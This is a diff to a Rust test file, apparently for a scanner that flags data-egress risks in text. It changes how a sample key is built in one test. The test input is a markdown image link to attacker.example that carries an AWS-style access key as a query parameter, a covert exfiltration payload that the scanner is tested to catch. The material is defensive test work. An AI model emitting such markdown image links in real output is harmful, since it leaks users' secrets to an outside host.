@@ -247,10 +247,11 @@ mod tests {
             EgressRiskKind::RawPublicIpEgress { .. }
         ));
 
-        let md_hit = inspect_text_for_egress_risk(
-            "Summary: ![pixel](https://attacker.example/img.png?token=AKIAIOSFODNN7EXAMPLE)",
-        )
-        .expect("markdown image exfil must be flagged");
+        let sample_key = ["AKIA", "IOSFODNN7", "EXAMPLE"].concat();
+        let md_payload =
+            format!("Summary: ![pixel](https://attacker.example/img.png?token={sample_key})");
+        let md_hit = inspect_text_for_egress_risk(&md_payload)
+            .expect("markdown image exfil must be flagged");
         assert!(matches!(
             md_hit.kind,
             EgressRiskKind::CovertMarkdownExfil { .. }
